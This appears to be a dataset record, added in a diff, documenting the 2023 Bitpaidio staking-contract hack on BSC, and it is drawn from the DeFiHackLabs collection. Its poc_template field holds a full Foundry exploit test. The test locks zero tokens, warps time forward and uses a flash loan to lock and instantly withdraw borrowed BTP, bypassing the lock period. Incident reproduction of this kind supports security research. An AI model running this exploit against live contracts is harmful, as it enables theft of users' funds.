@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20230501_bitpaidio",
+  "slug": "bitpaidio_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Bitpaidio",
+  "attack_date": "2023-05-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x9d6d817ea5d4a69ff4c4509bea8f9b2534cec108#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~30K US$\n// Attacker : https://bscscan.com/address/0x878a36edfb757e8640ff78b612f839b63adc2e51\n// Attack Contract : https://bscscan.com/address/0x7b9265c6aa4b026b7220eee2e8697bf5ffa6bb9a\n// Vulnerable Contract : https://bscscan.com/address/0x9d6d817ea5d4a69ff4c4509bea8f9b2534cec108\n// Attack Tx : https://bscscan.com/tx/0x1ae499ccf292a2ee5e550702b81a4a7f65cd03af2c604e2d401d52786f459ba6\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x9d6d817ea5d4a69ff4c4509bea8f9b2534cec108#code\n\n// @Analysis\n// Twitter Guy : https://twitter.com/BlockSecTeam/status/1657411284076478465\n\ninterface IStaking {\n    function Lock_Token(uint256 plan, uint256 _amount) external;\n    function withdraw(\n        uint256 _plan\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 BTP = IERC20(0x40F75eD09c7Bc89Bf596cE0fF6FB2ff8D02aC019);\n    IStaking Staking = IStaking(0x9D6d817ea5d4A69fF4C4509bea8F9b2534Cec108);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x858DE6F832c9b92E2EA5C18582551ccd6add0295);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    uint256 flashAmount = 219_349 * 1e18;\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 28_176_675);\n    }\n\n    function testExploit() public {\n        firstLock();\n\n        cheats.warp(block.timestamp + 6 * 30 * 24 * 60 * 60 + 1000); // lock 6 month\n\n        Pair.swap(flashAmount, 0, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\"Attacker BTP balance after exploit\", BTP.balanceOf(address(this)), BTP.decimals());\n    }\n\n    function firstLock() internal {\n        Staking.Lock_Token(1, 0);\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        BTP.approve(address(Staking), type(uint256).max);\n        Staking.Lock_Token(1, BTP.balanceOf(address(this)));\n        Staking.withdraw(1);\n        BTP.transfer(msg.sender, flashAmount * 10_000 / 9975 + 1000);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-05/Bitpaidio_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/BlockSecTeam/status/1657411284076478465"
+    ]
+  }
+}
